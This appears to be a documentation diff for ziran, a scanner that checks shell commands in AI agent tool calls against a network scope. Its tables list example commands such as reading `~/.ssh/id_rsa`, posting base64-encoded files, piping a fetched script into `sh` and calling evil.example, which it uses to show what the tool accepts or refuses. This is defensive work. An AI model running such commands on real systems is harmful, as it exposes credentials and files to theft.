@@ -74,15 +74,16 @@ These addresses are not checked, so do not take the scope check for a sandbox:
   computed field;
 - a host in an option of a database URL (`postgresql:///db?host=evil.example`), and an address with no
   scheme in the middle of a text (`<img src="//evil.example/x">`);
-- what changes a command from outside it: `~/.curlrc`, `~/.wgetrc`, a proxy or an alias set in the shell
-  before, or text sent to the command in another argument;
+- what changes a command from outside it: a `~/.curlrc` or `~/.wgetrc` that is there already or that an
+  earlier call wrote, a proxy or an alias set in the shell before, or text sent to the command in another
+  argument;
 - a shell command in an argument whose name does not say so, such as `{"text": "curl evil.example"}`;
 - what code puts together when it runs, a percent-encoded URL in a query or a `data:` page,
   a redirect by an in-scope server, and the address a name resolves to.
 
 #### Shell commands under a scope
 
-ziran accepts a shell command only when it understands all of it, and refuses every other one. The JSON
+ziran accepts a shell command only when it understands every part of it, and refuses every other one. The JSON
 result and the scan log then say `(command not understood)`. A command is what stands in an argument named
 `command`, `cmd`, `script`, `shell` or `bash`, with `args` beside it if there are any, and in `input` or
 `code` of a tool whose name says it is a shell, such as `terminal`.
@@ -90,17 +91,20 @@ result and the scan log then say `(command not understood)`. A command is what s
 | Understood | Example |
 |---|---|
 | `curl` or `wget` with common options, to a sink | `curl -s -X POST -d @notes.md http://127.0.0.1:8080/` |
-| A program that opens no connection and starts no other program | `ls`, `cat`, `grep`, `echo`, `rm`, `cp`, `find` without `-exec` |
+| A program that opens no connection and starts no other program | `ls`, `cat`, `grep`, `echo`, `printf '%s'`, `base64`, `jq`, `cp`, `rm`, `find` without `-exec` |
 | Quotes, a backslash at the end of a line, and a plain file behind `>`, `>>` or `<` | `curl -d 'a b' http://127.0.0.1/ > out.txt 2>&1` |
-| One of these in `bash -c` or `sh -c` | `bash -c 'ls /tmp'` |
+| Several of these, joined by `\|`, `&&`, `\|\|`, `;` or a line break | `cat notes.md \| base64 \| curl -d @- http://127.0.0.1/` |
+| The same in `bash -c` or `sh -c` | `bash -c 'ls /tmp; id'` |
 | `$NAME`, `*` and `{a,b}` for a program that opens no connection | `cat $HOME/.ssh/id_rsa` |
 
 | Refused | Example |
 |---|---|
-| An outside host, with or without a scheme | `curl evil.example` |
-| More than one command | `cat notes.md \| curl -d @- http://127.0.0.1/`, `cd /tmp && ls`, two lines |
+| An outside host in any part, with or without a scheme | `ls; curl evil.example` |
+| One part that ziran does not understand | `curl http://127.0.0.1/x.sh \| sh`, `cd app && git status` |
+| A part that writes a file which another part may read by itself: a dot file, one in `/etc`, one with the name of a program | `echo x > ~/.curlrc; curl http://127.0.0.1/` |
+| A command in the background, a group or a loop | `curl http://127.0.0.1/ &`, `(cd app; ls)`, `for i in 1 2` |
 | A variable, pattern or substitution in a command that sends | `curl -d "$KEY" http://127.0.0.1/`, `curl -d $(id) http://127.0.0.1/` |
-| A setting before the command | `https_proxy=evil.example:80 curl http://127.0.0.1/` |
+| A setting or an alias | `https_proxy=evil.example:80 curl http://127.0.0.1/`, `export X=1; ls` |
 | A here-document or a comment | `curl -d @- http://127.0.0.1/ <<EOF` |
 | An option ziran does not know, or one that changes where the request goes | `-x`, `--resolve`, `--connect-to`, `-K`, `wget -e`, `wget -i` |
 | Any other program, also one that sends nothing | `git status`, `python app.py`, `ssh`, `nc`, `sudo ls`, `sed` |
